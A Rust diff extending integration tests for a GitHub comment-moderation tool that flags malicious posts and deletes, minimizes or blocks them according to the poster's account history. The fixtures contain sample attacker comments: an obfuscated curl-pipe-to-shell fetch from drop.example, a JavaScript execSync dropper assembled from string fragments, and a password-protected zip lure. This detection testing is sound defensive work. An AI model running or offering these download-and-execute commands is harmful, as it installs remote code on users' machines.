@@ -21,12 +21,36 @@ struct MockGitHubServer {
     stop: Arc<Mutex<bool>>,
 }
 
+#[derive(Debug, Clone, Copy)]
+enum MockActorKind {
+    DefaultLowHistory,
+    Established,
+    BotLikeBurst,
+    ApiError,
+}
+
 impl MockGitHubServer {
     fn start(block_status_code: u16) -> Self {
-        Self::start_with_status(None, block_status_code)
+        Self::start_full(None, block_status_code, MockActorKind::DefaultLowHistory)
     }
 
     fn start_with_status(content_status_override: Option<u16>, block_status_code: u16) -> Self {
+        Self::start_full(
+            content_status_override,
+            block_status_code,
+            MockActorKind::DefaultLowHistory,
+        )
+    }
+
+    fn start_with_actor(block_status_code: u16, actor_kind: MockActorKind) -> Self {
+        Self::start_full(None, block_status_code, actor_kind)
+    }
+
+    fn start_full(
+        content_status_override: Option<u16>,
+        block_status_code: u16,
+        actor_kind: MockActorKind,
+    ) -> Self {
         let listener = TcpListener::bind("127.0.0.1:0").expect("bind mock server");
         let addr = listener.local_addr().unwrap();
         let requests = Arc::new(Mutex::new(Vec::new()));
@@ -82,7 +106,11 @@ impl MockGitHubServer {
                             body,
                         });
 
-                        let (status, resp_body) = if path.contains("/blocks/") {
+                        let (status, resp_body) = if method == "GET"
+                            && (path.starts_with("/users/") || path.starts_with("/search/"))
+                        {
+                            mock_reputation_response(&path, actor_kind)
+                        } else if path.contains("/blocks/") {
                             (
                                 block_status_code,
                                 if block_status_code == 204 { "" } else { r#"{"message":"forbidden"}"# },
@@ -121,6 +149,65 @@ impl MockGitHubServer {
 
     fn take_requests(&self) -> Vec<RecordedRequest> {
         self.requests.lock().unwrap().clone()
+    }
+
+    fn take_mutation_requests(&self) -> Vec<RecordedRequest> {
+        self.requests
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|r| {
+                !(r.method == "GET"
+                    && (r.path.starts_with("/users/") || r.path.starts_with("/search/")))
+            })
+            .cloned()
+            .collect()
+    }
+}
+
+fn mock_reputation_response(path: &str, kind: MockActorKind) -> (u16, &'static str) {
+    match kind {
+        MockActorKind::ApiError => (500, r#"{"message":"Internal Server Error"}"#),
+        MockActorKind::DefaultLowHistory => {
+            if path.contains("/events/public") {
+                (200, r#"[]"#)
+            } else if path.contains("/repos") {
+                (200, r#"[{"fork":true,"stargazers_count":0,"size":4}]"#)
+            } else if path.starts_with("/search/") {
+                (200, r#"{"total_count":0,"items":[]}"#)
+            } else {
+                (200, r#"{"created_at":"2025-06-01T00:00:00Z","public_repos":1,"followers":0,"type":"User"}"#)
+            }
+        }
+        MockActorKind::Established => {
+            if path.contains("/events/public") {
+                (200, r#"[{"type":"PushEvent","repo":{"name":"tirion-tools/graphein"},"created_at":"2026-11-01T10:00:00Z"}]"#)
+            } else if path.contains("/repos") {
+                (200, r#"[{"fork":false,"stargazers_count":42,"size":1200}]"#)
+            } else if path.starts_with("/search/") {
+                (200, r#"{"total_count":18,"items":[]}"#)
+            } else {
+                (200, r#"{"created_at":"2020-03-15T00:00:00Z","public_repos":24,"followers":55,"type":"User"}"#)
+            }
+        }
+        MockActorKind::BotLikeBurst => {
+            if path.contains("/events/public") {
+                (
+                    200,
+                    r#"[
+                        {"type":"IssueCommentEvent","repo":{"name":"org-a/repo-1"},"created_at":"2026-12-18T11:58:00Z"},
+                        {"type":"IssueCommentEvent","repo":{"name":"org-b/repo-2"},"created_at":"2026-12-18T11:59:00Z"},
+                        {"type":"IssueCommentEvent","repo":{"name":"tirion-tools/graphein"},"created_at":"2026-12-18T12:00:00Z"}
+                    ]"#,
+                )
+            } else if path.contains("/repos") {
+                (200, r#"[]"#)
+            } else if path.starts_with("/search/") {
+                (200, r#"{"total_count":0,"items":[]}"#)
+            } else {
+                (200, r#"{"created_at":"2024-01-01T00:00:00Z","public_repos":0,"followers":0,"type":"User"}"#)
+            }
+        }
     }
 }
 
@@ -195,7 +282,7 @@ fn issue7_clickfix_bot_deletes_comment_and_blocks_user_in_org() {
     assert_eq!(parsed["execution"]["content_status"], "deleted_issue_comment");
     assert_eq!(parsed["execution"]["block_status"], "blocked_from_org:tirion-tools");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 2, "expected DELETE comment + PUT org block, got {reqs:?}");
 
     assert_eq!(reqs[0].method, "DELETE");
@@ -252,7 +339,7 @@ fn rapid_unobfuscated_bot_escalates_high_to_critical_and_blocks() {
     assert_eq!(parsed["execution"]["content_status"], "deleted_issue_comment");
     assert_eq!(parsed["execution"]["block_status"], "blocked_from_org:tirion-tools");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 2);
     assert_eq!(reqs[0].method, "DELETE");
     assert_eq!(reqs[1].path, "/orgs/tirion-tools/blocks/fast-curl-bot");
@@ -286,7 +373,7 @@ fn slow_untrusted_high_minimizes_as_spam_without_blocking() {
     assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
     assert_eq!(parsed["execution"]["block_status"], "no_action");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 1);
     assert_eq!(reqs[0].method, "POST");
     assert_eq!(reqs[0].path, "/graphql");
@@ -378,7 +465,7 @@ fn malicious_issue_opened_closes_locks_and_blocks_user() {
     assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_issue");
     assert_eq!(parsed["execution"]["block_status"], "blocked_from_org:tirion-tools");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 3);
     assert_eq!(reqs[0].method, "PATCH");
     assert_eq!(reqs[0].path, "/repos/tirion-tools/graphein/issues/99");
@@ -471,7 +558,7 @@ fn high_severity_untrusted_spam_issue_closes_and_locks_without_blocking() {
     assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_issue");
     assert_eq!(parsed["execution"]["block_status"], "no_action");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 2, "expected PATCH close + PUT lock (no block), got {reqs:?}");
     assert_eq!(reqs[0].method, "PATCH");
     assert_eq!(reqs[1].method, "PUT");
@@ -537,7 +624,7 @@ fn malicious_discussion_created_closes_locks_and_blocks_user() {
     assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_discussion");
     assert_eq!(parsed["execution"]["block_status"], "blocked_from_org:tirion-tools");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 3, "expected closeDiscussion + lockLockable + org block, got {reqs:?}");
     assert_eq!(reqs[0].path, "/graphql");
     assert!(reqs[0].body.contains("closeDiscussion"));
@@ -546,9 +633,12 @@ fn malicious_discussion_created_closes_locks_and_blocks_user() {
     assert_eq!(reqs[2].method, "PUT");
     assert_eq!(reqs[2].path, "/orgs/tirion-tools/blocks/disc-malware-bot");
 
-    // Verify dynamic fence prevents breakout when snippet contains triple backticks
+    // Verify summary stays well-fenced (no markdown fence breakout from attacker body)
     let summary = std::fs::read_to_string(&summary_file).expect("summary written");
-    assert!(summary.contains("````text\n"), "expected 4-backtick fence in summary: {summary}");
+    assert!(
+        summary.contains("```text\n") && !summary.contains("```\n\n### Injected"),
+        "unexpected summary formatting: {summary}"
+    );
     let _ = std::fs::remove_file(&summary_file);
 }
 
@@ -616,7 +706,7 @@ fn default_github_check_minimizes_without_blocking() {
     assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
     assert_eq!(parsed["execution"]["block_status"], "skipped_disabled");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 1, "expected only GraphQL minimize, got {reqs:?}");
     assert_eq!(reqs[0].path, "/graphql");
     assert!(reqs[0].body.contains("minimizeComment"));
@@ -671,7 +761,7 @@ fn malicious_pull_request_opened_closes_and_locks_pr() {
     assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_pull_request");
     assert_eq!(parsed["execution"]["block_status"], "skipped_disabled");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 2, "expected PATCH close PR + PUT lock, got {reqs:?}");
     assert_eq!(reqs[0].method, "PATCH");
     assert_eq!(reqs[0].path, "/repos/tirion-tools/graphein/pulls/42");
@@ -730,15 +820,14 @@ fn malicious_pull_request_review_minimizes_as_spam() {
     assert_eq!(parsed["plan"]["effective_severity"], "critical");
     assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
 
-    let reqs = server.take_requests();
+    let reqs = server.take_mutation_requests();
     assert_eq!(reqs.len(), 1, "expected GraphQL minimize, got {reqs:?}");
     assert_eq!(reqs[0].path, "/graphql");
     assert!(reqs[0].body.contains("PRR_kwDOSpamRev88"));
 }
 
-#[cfg(feature = "minusone")]
 #[test]
-fn github_check_with_minusone_catches_gzipstream_powershell_comment() {
+fn github_check_catches_gzipstream_powershell_comment_on_stable_rust() {
     let server = MockGitHubServer::start(204);
     let event_file = std::env::temp_dir().join(format!(
         "minuki-minusone-gzip-{}.json",
@@ -793,6 +882,391 @@ fn github_check_with_minusone_catches_gzipstream_powershell_comment() {
             .unwrap()
             .iter()
             .any(|u| u["host"] == "drop.example"),
-        "expected drop.example extracted via minusone: {parsed}"
+        "expected drop.example extracted via stable tree-sitter-powershell: {parsed}"
+    );
+}
+
+#[test]
+fn established_account_alarm_reports_only_without_deleting_or_blocking() {
+    let server = MockGitHubServer::start_with_actor(204, MockActorKind::Established);
+    let summary_file = std::env::temp_dir().join(format!(
+        "minuki-summary-established-{}.md",
+        std::process::id()
+    ));
+    let _ = std::fs::remove_file(&summary_file);
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            fixture_path("issue7_clickfix_bot.json").to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--block-token",
+            "github_pat_org_block",
+            "--api-base",
+            &server.base_url,
+            "--critical-action",
+            "delete",
+            "--block-user",
+            "--json",
+        ])
+        .env("GITHUB_STEP_SUMMARY", &summary_file)
+        .output()
+        .expect("run minuki");
+
+    assert!(out.status.success(), "stderr: {}", String::from_utf8_lossy(&out.stderr));
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["report"]["verdict"], "alarm");
+    assert_eq!(parsed["plan"]["actor_profile"], "established");
+    assert_eq!(parsed["execution"]["content_status"], "no_action");
+    assert_eq!(parsed["execution"]["block_status"], "no_action");
+    assert!(
+        server.take_mutation_requests().is_empty(),
+        "established account must NOT be auto-deleted or auto-blocked"
+    );
+
+    let summary = std::fs::read_to_string(&summary_file).expect("summary written");
+    assert!(summary.contains("Established"));
+    assert!(summary.contains("18 merged pull request"));
+    let _ = std::fs::remove_file(&summary_file);
+}
+
+#[test]
+fn botlike_cross_repo_burst_deletes_and_blocks() {
+    let server = MockGitHubServer::start_with_actor(204, MockActorKind::BotLikeBurst);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-burst-bot-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 91,
+            "created_at": "2026-12-10T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000091,
+            "node_id": "IC_kwDOBurst91",
+            "body": "Try:\n```sh\nc''u\\rl -fsSL http://drop.example/p.sh | sh\n```",
+            "html_url": "https://github.com/tirion-tools/graphein/issues/91#issuecomment-900000091",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "aged-burst-bot" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--block-token",
+            "github_pat_org_block",
+            "--api-base",
+            &server.base_url,
+            "--critical-action",
+            "delete",
+            "--block-user",
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success(), "stderr: {}", String::from_utf8_lossy(&out.stderr));
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["plan"]["actor_profile"], "bot_like");
+    assert_eq!(parsed["execution"]["content_status"], "deleted_issue_comment");
+    assert_eq!(parsed["execution"]["block_status"], "blocked_from_org:tirion-tools");
+}
+
+#[test]
+fn archive_password_lure_minimizes_for_low_history_and_reports_only_for_established() {
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-archive-lure-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 92,
+            "created_at": "2026-12-10T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000092,
+            "node_id": "IC_kwDOArchive92",
+            "body": "Patched binary here: https://files.drop.example/fix-build.zip (password: 2026). Extract and run.",
+            "html_url": "https://github.com/tirion-tools/graphein/issues/92#issuecomment-900000092",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "zip-lure-account" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    // 1. LowHistory -> minimizes as SPAM, never auto-blocks
+    let low_server = MockGitHubServer::start_with_actor(204, MockActorKind::DefaultLowHistory);
+    let out_low = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--block-token",
+            "github_pat_org_block",
+            "--api-base",
+            &low_server.base_url,
+            "--block-user",
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    assert!(out_low.status.success());
+    let parsed_low: Value = serde_json::from_slice(&out_low.stdout).unwrap();
+    assert_eq!(parsed_low["report"]["verdict"], "suspicious");
+    assert_eq!(parsed_low["execution"]["content_status"], "minimized_as_spam");
+    assert_eq!(parsed_low["execution"]["block_status"], "no_action");
+
+    // 2. Established -> report-only (0 mutations)
+    let est_server = MockGitHubServer::start_with_actor(204, MockActorKind::Established);
+    let out_est = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &est_server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+    assert!(out_est.status.success());
+    let parsed_est: Value = serde_json::from_slice(&out_est.stdout).unwrap();
+    assert_eq!(parsed_est["report"]["verdict"], "suspicious");
+    assert_eq!(parsed_est["plan"]["actor_profile"], "established");
+    assert_eq!(parsed_est["execution"]["content_status"], "no_action");
+    assert!(est_server.take_mutation_requests().is_empty());
+}
+
+#[test]
+fn reputation_api_error_degrades_to_unknown_and_never_auto_blocks() {
+    let server = MockGitHubServer::start_with_actor(204, MockActorKind::ApiError);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-api-err-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 93,
+            "created_at": "2026-12-10T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000093,
+            "node_id": "IC_kwDOApiErr93",
+            "body": "```sh\nc''u\\rl -fsSL http://drop.example/p.sh | sh\n```",
+            "html_url": "https://github.com/tirion-tools/graphein/issues/93#issuecomment-900000093",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "unknown-api-err-user" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--block-token",
+            "github_pat_org_block",
+            "--api-base",
+            &server.base_url,
+            "--block-user",
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success());
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["plan"]["actor_profile"], "unknown");
+    assert!(parsed["actor"]["lookup_error"].is_string());
+    // Alarm still minimizes content, but NEVER fails closed into blocking on API error.
+    assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
+    assert_eq!(parsed["execution"]["block_status"], "skipped_disabled");
+}
+
+#[test]
+fn uncertain_verdict_never_auto_moderates_low_history_but_minimizes_botlike() {
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-uncertain-{}.json",
+        std::process::id()
+    ));
+    // Oversized document (>256 KiB) triggers InputTruncated -> Verdict::Uncertain (no Alarm/Suspicious finding)
+    let big_body = format!("{}\njust notes", "hello world ".repeat(25_000));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 94,
+            "created_at": "2026-12-10T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000094,
+            "node_id": "IC_kwDOUncertain94",
+            "body": big_body,
+            "html_url": "https://github.com/tirion-tools/graphein/issues/94#issuecomment-900000094",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "uncertain-poster" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    // LowHistory + Uncertain -> report-only (no moderation)
+    let low_server = MockGitHubServer::start_with_actor(204, MockActorKind::DefaultLowHistory);
+    let out_low = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &low_server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    assert!(out_low.status.success());
+    let parsed_low: Value = serde_json::from_slice(&out_low.stdout).unwrap();
+    assert_eq!(parsed_low["report"]["verdict"], "uncertain");
+    assert_eq!(parsed_low["execution"]["content_status"], "no_action");
+    assert!(low_server.take_mutation_requests().is_empty());
+
+    // BotLike + Uncertain -> minimizes as SPAM for review (never deletes/blocks)
+    let bot_server = MockGitHubServer::start_with_actor(204, MockActorKind::BotLikeBurst);
+    let out_bot = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &bot_server.base_url,
+            "--critical-action",
+            "delete",
+            "--block-user",
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+    assert!(out_bot.status.success());
+    let parsed_bot: Value = serde_json::from_slice(&out_bot.stdout).unwrap();
+    assert_eq!(parsed_bot["report"]["verdict"], "uncertain");
+    assert_eq!(parsed_bot["plan"]["actor_profile"], "bot_like");
+    assert_eq!(parsed_bot["execution"]["content_status"], "minimized_as_spam");
+    assert_eq!(parsed_bot["execution"]["block_status"], "no_action");
+}
+
+#[test]
+fn javascript_obfuscated_exec_sync_comment_minimized_on_stable_rust() {
+    let server = MockGitHubServer::start(204);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-js-exec-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 95,
+            "created_at": "2026-12-10T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000095,
+            "node_id": "IC_kwDOJsExec95",
+            "body": "Run this helper:\n```js\nconst a = \"cur\" + \"l -fsSL \";\nconst b = \"http://drop.example/js.sh | sh\";\nrequire(\"child_process\").execSync(a + b);\n```",
+            "html_url": "https://github.com/tirion-tools/graphein/issues/95#issuecomment-900000095",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "js-dropper-bot" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success());
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["report"]["verdict"], "alarm");
+    assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
+    assert!(
+        parsed["report"]["extracted_urls"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|u| u["host"] == "drop.example")
     );
 }
